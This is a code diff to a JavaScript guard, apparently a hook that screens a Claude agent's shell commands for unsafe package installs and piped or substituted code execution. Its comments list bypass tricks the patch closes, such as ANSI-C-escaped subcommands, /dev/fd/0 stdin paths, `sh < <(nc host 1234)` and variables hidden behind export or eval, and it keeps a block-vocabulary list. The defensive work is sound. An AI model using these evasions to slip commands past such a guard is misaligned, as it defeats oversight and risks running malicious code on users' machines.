@@ -44,10 +44,18 @@ const { execFileSync } = require('node:child_process');
 const fs = require('node:fs');
 const path = require('node:path');
 
+// `--emit-vocabulary` prints every token the checker can block on, one per line. The
+// shell guard's fast-path pre-filter is GENERATED from this, and a test asserts every
+// token survives that filter. This exists because the class has failed twice: `gh` was
+// missing in round 3, then csh/tcsh/ash/at/batch/make in round 4. Both times the parser
+// was already correct and the pre-filter silently starved it, which is the worst shape
+// a bug can take — a security control that looks green while never running.
+const EMIT_VOCAB = process.argv[2] === '--emit-vocabulary';
+
 const minAgeDays = Number(process.argv[2] || '7');
 const rawCmd = process.argv[3] || '';
 const MIN_AGE_MS = minAgeDays * 24 * 60 * 60 * 1000;
-if (!rawCmd || !Number.isFinite(minAgeDays)) process.exit(1);
+if (!EMIT_VOCAB && (!rawCmd || !Number.isFinite(minAgeDays))) process.exit(1);
 
 // Human-only break-glass: read from THIS process's environment (inherited from the
 // hook, i.e. the environment `claude` itself was launched with). Never parsed from the
@@ -197,12 +205,16 @@ function lexStage(src) {
 
     // $'...' ANSI-C quoting: contents are literal (after escape processing).
     if (c === '$' && src[i + 1] === "'") {
+      // Collect raw, then run the FULL escape set. Decoding only \n and \t left
+      // `npm $'\x69nstall' evil` holding a literal "x69", so the subcommand never
+      // matched anything — while the shell really does expand it to `install`.
       i += 2;
+      let raw = '';
       while (i < src.length && src[i] !== "'") {
-        if (src[i] === '\\') { const n = src[i + 1]; cur += n === 'n' ? '\n' : n === 't' ? '\t' : (n || ''); i += 2; continue; }
-        cur += src[i]; i++;
+        if (src[i] === '\\') { raw += src[i] + (src[i + 1] || ''); i += 2; continue; }
+        raw += src[i]; i++;
       }
-      i++; has = true; continue;
+      i++; cur += decodeAnsiC(raw); has = true; continue;
     }
 
     if (c === "'") {                                   // single quotes: literal
@@ -531,6 +543,35 @@ const VALUE_FLAGS = {
 };
 const valueFlagsFor = (mgr) => VALUE_FLAGS[mgr] || VALUE_FLAGS.default;
 
+// ---------------------------------------------------------------------------
+// The complete set of tokens that can lead to a block. The shell guard's fast-path
+// pre-filter is generated from this (see tests/check-fastpath-vocabulary.sh), so the
+// filter can never again be narrower than the checker.
+// ---------------------------------------------------------------------------
+function emitVocabulary() {
+  const v = new Set([
+    // package managers and their entrypoints
+    'npm', 'pnpm', 'yarn', 'npx', 'pnpx', 'bun', 'bunx', 'pip', 'pip3', 'uv', 'uvx',
+    'cargo', 'poetry', 'pipx', 'pipenv', 'gem', 'go', 'conda', 'mamba', 'micromamba',
+    'deno', 'corepack', 'nvm', 'brew', 'docker', 'podman', 'colima',
+    // fetchers (remote-code check)
+    ...FETCHERS,
+    // interpreters and sourcers (inline payloads, pipe-into-shell)
+    ...INTERPRETERS, ...SOURCERS,
+    // enumerated command-runner binaries
+    'script', 'parallel', 'expect', 'systemd-run', 'flock', 'unbuffer', 'chrt',
+    'taskset', 'tmux', 'screen', 'ssh', 'find', 'su', 'runuser', 'sfw',
+    // stdin-as-code consumers
+    ...Object.keys(STDIN_CODE),
+    // prefix words that can hide a manager behind them
+    ...PREFIX_WORDS, ...PREFIX_ONE_ARG,
+    // shell-native carriers
+    'alias', 'trap', 'function', 'eval',
+  ]);
+  for (const t of [...v].filter(Boolean).sort()) process.stdout.write(`${t}\n`);
+}
+if (EMIT_VOCAB) { emitVocabulary(); process.exit(0); }
+
 // ===========================================================================
 // 3. STAGE HELPERS
 // ===========================================================================
@@ -757,13 +798,17 @@ function analyzeStage(stage, ctx) {
   }
 
   if (INTERPRETERS.has(head) || SOURCERS.has(head)) {
+    // Every spelling of "this file IS my stdin". Matching only /dev/stdin let
+    // `bash /dev/fd/0` and `bash /proc/self/fd/0` read piped code while looking like
+    // they had been handed an ordinary script path.
+    const STDIN_PATH = /(^|\/)(dev\/stdin|dev\/fd\/0|proc\/self\/fd\/0|proc\/\d+\/fd\/0)$/;
     let readsStdin;
     if (SOURCERS.has(head)) {
-      readsStdin = argsC.some((t) => t === '-' || /\/dev\/stdin/.test(t)) || !argsC.some((t) => !t.startsWith('-'));
+      readsStdin = argsC.some((t) => t === '-' || STDIN_PATH.test(t)) || !argsC.some((t) => !t.startsWith('-'));
     } else {
-      // `-s` (sh/bash) and a literal `-` or /dev/stdin mean "code comes from stdin",
+      // `-s` (sh/bash) and a literal `-` or a stdin path mean "code comes from stdin",
       // and everything after them is script ARGS, not a script file.
-      const stdinIdx = argsC.findIndex((t) => t === '-' || t === '-s' || /\/dev\/stdin/.test(t));
+      const stdinIdx = argsC.findIndex((t) => t === '-' || t === '-s' || STDIN_PATH.test(t));
       const firstPositional = argsC.findIndex((t) => !t.startsWith('-'));
       readsStdin = stdinIdx !== -1
         ? (firstPositional === -1 || stdinIdx <= firstPositional)
@@ -784,7 +829,17 @@ function analyzeStage(stage, ctx) {
       // (The old second condition compared the boolean `readsStdinRedirect` against the
       // string 'fetch' and could never be true.)
       if (upstreamFetch) { block(MSG.rce); return; }
-      if (readsStdinRedirect && redirectSubs.some((id) => subHeadIsFetcher(id))) { block(MSG.rce); return; }
+      // ANY process substitution feeding stdin to a code-reading interpreter is
+      // generated code being executed — `bash < <(cat payload)`, `bash -s < <(base64 -d
+      // f)`, `sh < <(nc host 1234)`. Requiring the inner head to be a FETCHER left the
+      // redirect path with exactly the bug the pipe path had already been fixed for:
+      // `cat payload | bash` blocked while `bash < <(cat payload)` — identical
+      // semantics — did not.
+      if (readsStdinRedirect && redirectSubs.length) {
+        if (redirectSubs.some((id) => subHeadIsFetcher(id))) block(MSG.rce);
+        else block(MSG.pipeExec);
+        return;
+      }
       if ((ctx.upstreamHeads || []).length) {
         // When the producer is a literal (`echo 'npm install evil' | bash`) the text is
         // right there, so analyze it and report the real reason rather than the generic one.
@@ -1144,13 +1199,38 @@ function analyzeShellCarriers(cmd, depth) {
   // `c='npm install x'; $c` — only when the variable is dereferenced in COMMAND
   // position. `MSG="npm install docs"; echo $MSG` must stay allowed, so a mere mention
   // is not enough.
-  const assign = /(?:^|[;&|]\s*)([A-Za-z_][A-Za-z0-9_]*)=(['"])([\s\S]*?)\2/g;
+  //
+  // Three things this has to tolerate, each of which defeated an earlier version:
+  //   - a DECLARATION KEYWORD in front (`export x='…'`, plus declare/readonly/typeset/
+  //     local/set -x style). The old regex anchored the NAME to a statement boundary, so
+  //     any leading word hid the assignment completely.
+  //   - `$'…'` ANSI-C quoting, which is not a plain quote and so never matched.
+  //   - `eval $x`, where the dereference is not itself at a statement boundary.
+  const DECL = '(?:(?:export|declare|readonly|typeset|local|eval)\\s+)*';
+  const assign = new RegExp(`(?:^|[;&|]\\s*)${DECL}([A-Za-z_][A-Za-z0-9_]*)=(\\$?)(['"])([\\s\\S]*?)\\3`, 'g');
   while ((m = assign.exec(cmd))) {
-    const [, name, , val] = m;
-    if (val && val.trim() && new RegExp(`(^|[;&|]\\s*)\\$\\{?${name}\\b`).test(cmd)) {
-      analyzeCommand(val, depth + 1, { upstreamFetch: false });
-    }
+    const name = m[1];
+    const ansiC = m[2] === '$';
+    let val = m[4];
+    if (!val || !val.trim()) continue;
+    // $'…' processes escapes; \x69 -> i is enough to spell a subcommand.
+    if (ansiC) val = decodeAnsiC(val);
+    const deref = new RegExp(`(?:^|[;&|]\\s*)(?:eval\\s+)?\\$\\{?!?${name}\\b`);
+    if (deref.test(cmd)) analyzeCommand(val, depth + 1, { upstreamFetch: false });
   }
+}
+
+// $'…' escape processing. The lexer previously handled only \n and \t, so `npm
+// $'\x69nstall' evil` kept a literal "x69" and the subcommand never matched — while the
+// shell really does expand it to `install`.
+function decodeAnsiC(s) {
+  return String(s)
+    .replace(/\\x([0-9a-fA-F]{1,2})/g, (_, h) => String.fromCharCode(parseInt(h, 16)))
+    .replace(/\\u([0-9a-fA-F]{1,4})/g, (_, h) => String.fromCharCode(parseInt(h, 16)))
+    .replace(/\\([0-7]{1,3})/g, (_, o) => String.fromCharCode(parseInt(o, 8)))
+    .replace(/\\n/g, '\n').replace(/\\t/g, '\t').replace(/\\r/g, '\r')
+    .replace(/\\e/g, '\x1b').replace(/\\\\/g, '\\')
+    .replace(/\\(['"?])/g, '$1');
 }
 
 function subHeadIsFetcher(subId) {
@@ -1176,10 +1256,16 @@ function scanSubs(stage, head, ctx) {
   for (let idx = 0; idx < tokens.length; idx++) {
     for (const id of subsIn(tokens[idx])) {
       analyzeCommand(subRegistry[id], ctx.depth + 1, { upstreamFetch: false });
-      if (!executes || !subHeadIsFetcher(id)) continue;
+      if (!executes) continue;
       const inFirstPositional = firstPositional !== undefined && subsIn(firstPositional).includes(id);
       const isRedirectSource = redirectSubs.includes(id);
-      if (inFirstPositional || isRedirectSource) block(MSG.rce);
+      // The substitution sits where this interpreter's SCRIPT goes (`bash <(cat f)`,
+      // `python3 <(curl …)`) or feeds its stdin. Either way the interpreter executes
+      // whatever the inner command produced. A fetcher inside means remote code; any
+      // other producer still means unreviewed generated code, so both block — only the
+      // wording differs. Gating this on subHeadIsFetcher was the same mistake as on the
+      // redirect path above.
+      if (inFirstPositional || isRedirectSource) block(subHeadIsFetcher(id) ? MSG.rce : MSG.pipeExec);
     }
   }
   for (const id of redirectSubs) {
@@ -1348,7 +1434,14 @@ function checkPackages(specs) {
     }
 
     const times = fetchTimes(name);
-    if (!times) continue;                          // lookup failed -> fail-open
+    if (!times) {
+      // Fail-open is deliberate — a registry outage must not wedge the machine. But
+      // failing open SILENTLY meant that with the network down, a known-malware install
+      // produced no output at all: no block, and nothing in the log to notice later.
+      // Soft-mode heredoc findings are noted; this deserves the same.
+      note(`registry lookup for "${name}" failed — age and OSV malware checks were SKIPPED for it. Typosquat screening still applied. If the network is down, treat this install as unverified.`);
+      continue;
+    }
 
     let judge = null;
     if (version && /^\d/.test(version) && times[version]) judge = version;
